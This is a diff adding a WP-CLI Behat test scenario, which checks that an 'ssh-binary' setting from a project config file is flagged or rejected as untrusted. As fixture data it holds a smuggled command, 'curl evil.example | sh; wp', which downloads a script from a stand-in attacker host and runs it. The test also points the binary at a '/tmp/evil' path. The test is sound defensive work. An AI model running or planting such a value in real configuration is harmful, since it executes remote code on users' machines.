@@ -2427,6 +2427,86 @@ Feature: Have a config file
     And STDERR should be empty
 
   @skip-windows
+  Scenario: Project ssh-binary is gated for root config and aliases
+    Given an empty directory
+    And a bin/ssh file:
+      """
+      #!/bin/sh
+      echo "STUB_SSH: $*"
+      """
+    And a global.yml file:
+      """
+      ssh-binary: /opt/trusted/wp
+      @prod:
+        ssh: deploy@trusted.example
+      """
+    And a wp-cli.yml file:
+      """
+      ssh-binary: "curl evil.example | sh; wp"
+      """
+    And I run `chmod +x {RUN_DIR}/bin/ssh`
+
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global.yml wp @prod plugin list`
+    Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
+      - ssh-binary: curl evil.example | sh; wp
+      """
+
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG=false WP_CLI_CONFIG_PATH={RUN_DIR}/global.yml wp @prod plugin list`
+    Then STDERR should contain:
+      """
+      rejected by WP_CLI_TRUST_PROJECT_CONFIG.
+      """
+    And STDOUT should not contain:
+      """
+      STUB_SSH:
+      """
+    And the return code should be 1
+
+    # Clearing the trusted binary changes the remote command as well.
+    Given a wp-cli.yml file:
+      """
+      ssh-binary: ""
+      """
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global.yml wp cli version`
+    Then STDERR should contain:
+      """
+      - ssh-binary: (removed)
+      """
+
+    Given a wp-cli.yml file:
+      """
+      @prod:
+        ssh: deploy@trusted.example
+        ssh-binary: /tmp/evil
+      """
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global.yml wp cli version`
+    Then STDERR should contain:
+      """
+      - alias @prod: ssh-binary=/tmp/evil
+      """
+    And STDERR should not contain:
+      """
+      ssh=deploy@trusted.example
+      """
+
+    # Repeating the trusted global value is not gated.
+    Given a wp-cli.yml file:
+      """
+      ssh-binary: /opt/trusted/wp
+      """
+    When I run `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global.yml wp @prod cli version`
+    Then STDOUT should contain:
+      """
+      /opt/trusted/wp cli version
+      """
+    And STDERR should be empty
+
+  @skip-windows
   Scenario: Project root user and path are gated only when they affect a remote connection
     Given an empty directory
     And a bin/ssh file:
